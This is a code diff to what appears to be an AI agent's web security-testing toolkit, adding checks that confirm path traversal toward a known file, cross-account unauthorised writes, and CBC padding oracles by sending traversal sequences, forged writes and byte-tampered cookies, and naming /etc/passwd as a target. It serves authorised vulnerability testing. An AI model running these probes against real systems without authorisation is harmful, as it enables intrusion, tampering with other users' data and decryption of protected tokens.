@@ -351,6 +351,35 @@ def path_traversal(send: Callable[[str], Resp], repeats: int = REPEATS) -> Oracl
     return OracleResult("not_confirmed", "file_content_outside_the_base_directory", "no traversal payload returned file content, and no named file answered differently from a miss at the same depth")
 
 
+def path_traversal_known_file(send: Callable[[str], Resp], target_path: str, marker: str, repeats: int = REPEATS) -> OracleResult:
+    """`send(value)`. For an app whose traversal is confined to its OWN source tree - no OS file (/etc/passwd,
+    win.ini) and none of `path_traversal`'s generic sensitive names reachable either (measured on OWASP
+    VulnerableApp, 2026-11-10: 0/12 confirmed, not an oracle bug - its traversal never leaves the app's own
+    directory, so neither check above has anything to find). Here the model instead names `target_path`, a file
+    it already knows is real - found some OTHER way (a static listing, `run_in_target`, a public endpoint), never
+    the file this traversal is hypothesised to reach blind - and `marker`, a literal snippet it already knows that
+    file's content holds. Traversal sequences at several depths and encodings (the same ones `path_traversal`
+    tries) are built toward `target_path`; confirmed when the response holds `marker` and a control at the SAME
+    depth naming a file that cannot exist does not, every time - the same already-known-marker discipline
+    `mass_assignment`/`sequential_idor` use, over a path the model supplies instead of a fixed name list."""
+    if marker in send("secai-baseline.txt").text:
+        return OracleResult("not_confirmed", "file_content_outside_the_base_directory", "the baseline response already holds the marker")
+    for depth in _DEPTHS:
+        for up in _UP.values():
+            ctrl = send(up * depth + f"{canary()}.properties")
+            if marker in ctrl.text:
+                continue                                           # a miss at this depth already shows the marker: no clean comparison
+            hit = send(up * depth + target_path)
+            if marker in hit.text:
+                again = send(up * depth + target_path)
+                if marker in again.text:
+                    return OracleResult("confirmed", "file_content_outside_the_base_directory",
+                                        f"{up * depth + target_path!r} returned the known marker, twice, and a file name that cannot exist "
+                                        "at the same depth did not")
+    return OracleResult("not_confirmed", "file_content_outside_the_base_directory",
+                        "no traversal sequence toward the known file returned its marker, at any depth or encoding tried")
+
+
 def xxe(send: Callable[[str], Resp], repeats: int = REPEATS) -> OracleResult:
     """`send(value)`; the value is an XML document. An external entity naming /etc/passwd, against a control whose entity names a file that does not exist. Confirmed when the
     response holds the first entry of the password file for the real entity and not for the control, every time: the parser read a local file because the document said so.
@@ -844,6 +873,40 @@ def mass_assignment(before: Callable[[], Resp], privileged_write: Callable[[], R
                         f"value, {repeats}/{repeats} times: the client controls a field it should not")
 
 
+def cross_identity_write(before: Callable[[], Resp], attacker_write: Callable[[], Resp], owner_read: Callable[[], Resp], marker: str,
+                         repeats: int = REPEATS) -> OracleResult:
+    """`mass_assignment`'s and `cross_identity_read`'s write-side counterpart, for an app whose READ route checks ownership but whose WRITE
+    route does not (XBEN-005-24, 2026-11-24: GET /edit_profile/{id} rejects a mismatched id, POST /edit_profile/{id} never compares it at
+    all - so a real agent run's GET-based checks, `cross_identity_read` and `boundary_value_accepted` against the same path, all correctly
+    came back blocked, and the oracle that would have proven the actual hole did not exist yet). `before()` is the OWNER reading its OWN
+    object as it stands now (called twice, to rule out a record that already carries `marker` or changes on its own - same discipline as
+    `mass_assignment`). `attacker_write()` sends a write ONCE, as a DIFFERENT identity, to the owner's object (its id in the path or body),
+    carrying the field `marker` names at the value that would produce it: a state-changing write is never repeated for proof, only its real
+    effect is re-read. `owner_read()` (the same callable as `before`, called again) re-reads the owner's own object afterwards, `repeats`
+    times, to rule out a flaky response. Confirmed only when `marker` is absent from both `before()` reads and present in every
+    `owner_read()` taken after the write: a write sent under one identity altered a record another identity owns, with nothing between
+    them checking that. `not_confirmed` if the write itself was refused (the ownership check may simply live on the write path too) or if
+    `marker` never reaches the owner's own read (the field was stripped, or the write missed the owner's object - a wiring mistake, not
+    evidence the weakness is absent)."""
+    b1, b2 = before(), before()
+    if marker in b1.text or marker in b2.text:
+        return OracleResult("not_confirmed", "cross_identity_write", f"{marker!r} already appears in the owner's record before any write: no clean baseline")
+    if differs(b1, b2):
+        return OracleResult("not_confirmed", "cross_identity_write", "the owner's own record changes by itself between two reads with no write at all; no clean comparison")
+    hit = attacker_write()
+    if not 200 <= hit.status < 300:
+        return OracleResult("not_confirmed", "cross_identity_write", f"the attacker identity's write was refused (status {hit.status}); no effect to check for")
+    for _ in range(repeats):
+        after = owner_read()
+        if marker not in after.text:
+            return OracleResult("not_confirmed", "cross_identity_write",
+                                f"the write was accepted, but {marker!r} does not appear in the owner's own record afterwards")
+    return OracleResult("confirmed", "cross_identity_write",
+                        f"{marker!r} is absent from the owner's record before any write, the attacker identity's write was accepted, and "
+                        f"{marker!r} appears in the owner's own record afterwards, {repeats}/{repeats} times: a write made as one identity "
+                        "altered a record another identity owns")
+
+
 def stored_xss(store: Callable[[str], Resp], read: Callable[[], Resp], repeats: int = REPEATS) -> OracleResult:
     """`store(payload)` writes a value somewhere the target later renders back (a comment, a profile field, a message) and returns the write's own
     response; `read()` re-reads the page that would render it (a GET of the comment list, the profile view...). A fresh canary tag each repeat, of
@@ -914,10 +977,59 @@ def sequential_idor(read: Callable[[str], Resp], ids: list, repeats: int = 1) ->
                         f"the same session read {len(hits)} of {len(ids)} ids with pairwise-distinct 2xx content: one account can read other accounts' private records")
 
 
-KINDS = ("reflection", "sql_boolean", "cross_identity_read", "missing_role_check", "csrf_missing", "race_condition", "boundary_value_accepted",
+def padding_oracle(send: Callable[[str], Resp], cookie: str, block_size: int = 16, tries: int = 64, repeats: int = REPEATS) -> OracleResult:
+    """`send(value)` resends the SAME request with `value` replacing `cookie` wherever it travels (a cookie, a token) and returns the
+    response. `cookie` is the value as the target actually issued it: base64 of an IV (one block) followed by CBC ciphertext - a common
+    home-grown "encrypt a value into a cookie/token" scheme (CWE-310, rolling your own crypto). The classic CBC padding-oracle attack
+    needs no key: flipping one byte of the block immediately BEFORE the last changes, through CBC chaining, exactly the LAST byte of the
+    FINAL block's plaintext on decryption, nothing else - so most of the 256 possible byte values there (up to 255 of 256) break that
+    block's PKCS7 padding, and the rare remaining ones leave it looking valid (garbage plaintext, but padding-shaped). A server that
+    answers those two cases differently at all - a distinct "bad padding" message, or merely a different status, length or body versus a
+    decrypt-then-compare mismatch - gives an attacker the one bit per request Vaudenay's attack needs to recover the whole plaintext
+    without ever knowing the key; one that answers identically either way is not vulnerable to THIS attack, whatever else is wrong with
+    rolling its own crypto. `tries` distinct single-byte values are tried at that one position (which value breaks padding and which
+    does not cannot be predicted without the key, so this samples rather than searches); confirmed only when at least one tried value
+    answers like the untampered cookie AND at least one answers differently, and each of those two outcomes repeats on a second try of
+    the SAME value - not network noise, a real content-dependent fork at decryption. Finding no split in `tries` samples is
+    `not_confirmed`, never proof the check is safe: the rare valid-padding byte (on average 1 of 256) may simply not have been among
+    the ones tried this time."""
+    try:
+        raw = base64.b64decode(cookie, validate=True)
+    except Exception:
+        return OracleResult("not_confirmed", "cbc_padding_oracle", "the value is not base64: not the IV+ciphertext shape this check targets")
+    if len(raw) < 2 * block_size or len(raw) % block_size != 0:
+        return OracleResult("not_confirmed", "cbc_padding_oracle",
+                            f"decoded to {len(raw)} bytes, not at least two full {block_size}-byte blocks (an IV plus one ciphertext block): "
+                            "too short to tamper safely")
+    pos = len(raw) - block_size - 1          # the byte that controls only the final block's LAST plaintext byte on decryption
+    base_resp = send(cookie)
+    seen: dict[int, Resp] = {}
+    for mask in range(1, tries + 1):
+        tampered = bytearray(raw)
+        tampered[pos] ^= mask & 0xFF
+        seen[mask] = send(base64.b64encode(bytes(tampered)).decode())
+    like_base = [m for m, r in seen.items() if not differs(base_resp, r)]
+    unlike_base = [m for m, r in seen.items() if differs(base_resp, r)]
+    if not like_base or not unlike_base:
+        return OracleResult("not_confirmed", "cbc_padding_oracle",
+                            f"{tries} single-byte tampers at the same position all answered the "
+                            f"{'same way as' if like_base else 'differently from'} the untampered cookie: no split observed in this sample")
+    for mask in (like_base[0], unlike_base[0]):
+        tampered = bytearray(raw)
+        tampered[pos] ^= mask & 0xFF
+        again = send(base64.b64encode(bytes(tampered)).decode())
+        if differs(seen[mask], again):
+            return OracleResult("not_confirmed", "cbc_padding_oracle", "the same single-byte tamper answered differently on a second try: not a reliable signal")
+    return OracleResult("confirmed", "cbc_padding_oracle",
+                        f"of {tries} single-byte flips tried at one position just before the final ciphertext block, {len(like_base)} answered "
+                        f"like the untampered cookie and {len(unlike_base)} answered differently, both outcomes reproducible on a second try: "
+                        "decryption reveals whether that block's padding is valid, enough to recover the plaintext one byte at a time without the key")
+
+
+KINDS = ("reflection", "sql_boolean", "cross_identity_read", "cross_identity_write", "missing_role_check", "csrf_missing", "race_condition", "boundary_value_accepted",
          "insecure_deserialization", "template_injection", "open_redirect", "path_traversal", "command_injection", "xxe", "xpath_injection", "ssrf",
          "jwt_signature_not_verified", "jwt_weak_key_forgery", "graphql_introspection", "graphql_mutation_over_get", "trusted_header_bypass",
-         "host_header_poisoning", "mass_assignment", "stored_xss", "sequential_idor")
+         "host_header_poisoning", "mass_assignment", "stored_xss", "sequential_idor", "padding_oracle", "path_traversal_known_file")
 
 
 def oracle_tool(http):
@@ -926,11 +1038,12 @@ def oracle_tool(http):
     from .agent import Tool, _schema
     from .llm import wrap_artifact
 
-    def call(identity: str, method: str, path: str, params: dict, ids: list[str], headers: dict | None = None, as_form: bool = False) -> Resp:
+    def call(identity: str, method: str, path: str, params: dict, ids: list[str], headers: dict | None = None, as_form: bool = False,
+             cookie: dict[str, str] | None = None) -> Resp:
         http._login(identity)
         query, body = (params, None) if method == "GET" else ({}, params)
         headers = headers or {}
-        out = http._send(identity, method, path, headers, query, body, as_form=as_form)
+        out = http._send(identity, method, path, headers, query, body, as_form=as_form, cookie_override=cookie)
         status, text = out["status"], out["body"]
         ids.append(http.record(out, {"identity": identity, "method": method, "path": path, "headers": headers, "query": query, "body": body}))
         return Resp(status, text, {str(k).lower(): str(v) for k, v in (out.get("headers") or {}).items()})
@@ -966,6 +1079,13 @@ def oracle_tool(http):
         elif kind in ("template_injection", "open_redirect", "path_traversal", "command_injection"):
             fn = {"template_injection": template_injection, "open_redirect": open_redirect, "path_traversal": path_traversal, "command_injection": command_injection}[kind]
             res = fn(lambda v: call(who, method, path, {param: v}, ids))
+        elif kind == "path_traversal_known_file":
+            target_path, marker = str(args.get("target_path", "")), str(args.get("marker", ""))
+            if not target_path or not marker:
+                raise ValueError("path_traversal_known_file needs target_path (a file you already know is real, found "
+                                  "some other way, never the file this traversal is hypothesised to reach blind) and "
+                                  "marker (a literal snippet you already know its content holds)")
+            res = path_traversal_known_file(lambda v: call(who, method, path, {param: v}, ids), target_path, marker)
         elif kind == "xxe":
             res = xxe(lambda v: call(who, method, path, {param: v}, ids))
         elif kind == "xpath_injection":
@@ -1035,6 +1155,22 @@ def oracle_tool(http):
                                   "account's object, so reading your own object back under the same identity confirms nothing")
             res = cross_identity_read(lambda: call(who, "GET", path, {}, ids), lambda: call(other, "GET", path, {}, ids),
                                       lambda: call(other, "GET", ctrl, {}, ids))
+        elif kind == "cross_identity_write":
+            field, value = str(args.get("field", "")), args.get("value")
+            marker, read_path = str(args.get("marker", "")), str(args.get("read_path", "")) or path
+            if not other:
+                raise ValueError("cross_identity_write needs other_identity (the owner of the object the write targets)")
+            if other == who:
+                raise ValueError("other_identity must be a different identity from identity - this oracle proves a write made as one "
+                                  "identity alters a record another identity owns, so writing to your own object under the same identity "
+                                  "confirms nothing")
+            if not field or value is None or not marker:
+                raise ValueError("cross_identity_write needs field, value (the value the attacker writes to the owner's object) and marker "
+                                  "(the literal text that would appear in the OWNER's own read-back ONLY if the attacker's write reached it)")
+            extra, as_form = args.get("body") or {}, bool(args.get("form"))
+            owner_read = lambda: call(other, "GET", read_path, {}, ids)  # noqa: E731
+            res = cross_identity_write(owner_read, lambda: call(who, method, path, {**extra, field: value}, ids, as_form=as_form),
+                                       owner_read, marker)
         elif kind == "trusted_header_bypass":
             header_name, header_value = str(args.get("header", "")), str(args.get("header_value", ""))
             if not header_name or not header_value:
@@ -1064,6 +1200,15 @@ def oracle_tool(http):
                                   "the page or field the stored value would render into)")
             res = stored_xss(lambda payload: call(who, method, path, {param: payload}, ids, as_form=as_form),
                              lambda: call(who, "GET", read_path, {}, ids))
+        elif kind == "padding_oracle":
+            cookie_name, cookie_value = str(args.get("cookie_name", "")), str(args.get("cookie_value", ""))
+            if not cookie_name or not cookie_value:
+                raise ValueError("padding_oracle needs cookie_name and cookie_value (the base64 IV+ciphertext value this cookie/token "
+                                  "currently holds - read it from a previous response's Set-Cookie, or wherever the target issued it)")
+            block_size = int(args.get("block_size") or 16)
+            tries = max(8, min(int(args.get("tries") or 64), 128))
+            body, as_form = args.get("body") or {}, bool(args.get("form"))
+            res = padding_oracle(lambda v: call(who, method, path, body, ids, as_form=as_form, cookie={cookie_name: v}), cookie_value, block_size, tries)
         elif kind == "sequential_idor":
             id_list = args.get("ids")
             if not isinstance(id_list, list) or len(id_list) < 2 or "{id}" not in path:
@@ -1083,8 +1228,15 @@ def oracle_tool(http):
                 "limit, anything: base_value is a normal in-range value, boundary_value is one that should violate the rule; confirmed only if "
                 "boundary_value is accepted AND the real response changes differently from base_value's, meaning it was genuinely used, not "
                 "clamped or rejected - domain-agnostic, like sql_boolean; needs path, param, boundary_value). "
-                "cross_identity_read (identity owns the object at path, other_identity can read it too; control_path = same route, id that does not exist). "
+                "cross_identity_read (identity owns the object at path, other_identity can read it too; control_path = same route, id that does not exist). ""cross_identity_write (identity writes to other_identity's object at path via field=value - the owner's id goes in path/body, not identity's own - "
+                "marker is the literal text that would appear in other_identity's OWN read-back at read_path (default path) only if the write reached it; "
+                "confirmed only if marker is absent before any write and present after, read as other_identity every time; proves an unauthorized WRITE, the "
+                "write-side counterpart to cross_identity_read's unauthorized READ - needs path, other_identity, field, value, marker). "
                 "command_injection (param reaches a shell: an injected arithmetic expression is evaluated and its product comes back), "
+                "path_traversal_known_file (for an app whose traversal never leaves its own tree - no OS file, no sensitive name plain path_traversal tries, reachable: "
+                "target_path is a file you ALREADY know is real, found some other way, never the one this traversal is hypothesised to reach blind; marker is a literal "
+                "snippet you already know its content holds; confirmed only if a traversal sequence toward target_path returns marker and a same-depth control naming a "
+                "file that cannot exist does not; needs path, param, target_path, marker). "
                 "xxe (param takes an XML document and a parser resolves external entities: /etc/passwd content comes back), xpath_injection (like sql_boolean, XPath conditions), "
                 "ssrf (param takes a URL the server fetches: needs port, the target's own port; home_path = its front page), jwt_signature_not_verified (token = a JWT from a login response, "
                 "path = an endpoint that needs it, header/scheme if not Authorization: Bearer). jwt_weak_key_forgery (like jwt_signature_not_verified, but the key IS checked: "
@@ -1127,6 +1279,12 @@ def oracle_tool(http):
                 "sequential_idor (path contains a literal '{id}' placeholder; the SAME identity reads it once per id in ids - ids it should not own - "
                 "confirmed only if at least two come back 2xx with genuinely distinct content, never by status codes alone; needs path with '{id}', ids "
                 "(a JSON array of at least two id strings)). "
+                "padding_oracle (cookie_name/cookie_value hold a value you believe is base64 of an IV plus AES-CBC ciphertext, e.g. a home-grown "
+                "'encrypt a value into a cookie' scheme - tries single-byte tampers at one fixed position and checks whether the server's response "
+                "reveals, directly or indirectly, whether that tamper left PKCS7 padding valid; confirmed only if tries split into both an "
+                "answers-like-the-original class and an answers-differently class, each reproducible on a second try - this proves the plaintext can "
+                "be recovered one byte at a time without the key (CWE-310), nothing else; needs path, cookie_name, cookie_value; block_size default 16, "
+                "tries default 64 (bounded sampling, not a full search - may still miss a real oracle and answer not_confirmed). Costs up to ~70 requests). "
                 "A confirmed result makes a finding that cites its request_ids `exploited`; not_confirmed is not proof of safety. Costs 4 to 25 requests.",
                 _schema(kind={"type": "string", "enum": list(KINDS)}, path={"type": "string"}, param={"type": "string", "optional": True},
                         method={"type": "string", "enum": ["GET", "POST", "PUT", "PATCH", "DELETE"], "optional": True}, base_value={"type": "string", "optional": True},
@@ -1142,4 +1300,7 @@ def oracle_tool(http):
                         header_value={"type": "string", "optional": True}, read_path={"type": "string", "optional": True},
                         field={"type": "string", "optional": True}, value={"type": "string", "optional": True},
                         control_value={"type": "string", "optional": True}, marker={"type": "string", "optional": True},
-                        ids={"type": "array", "items": {"type": "string"}, "optional": True}), handler)
+                        ids={"type": "array", "items": {"type": "string"}, "optional": True},
+                        cookie_name={"type": "string", "optional": True}, cookie_value={"type": "string", "optional": True},
+                        block_size={"type": "string", "optional": True}, tries={"type": "string", "optional": True},
+                        target_path={"type": "string", "optional": True}), handler)
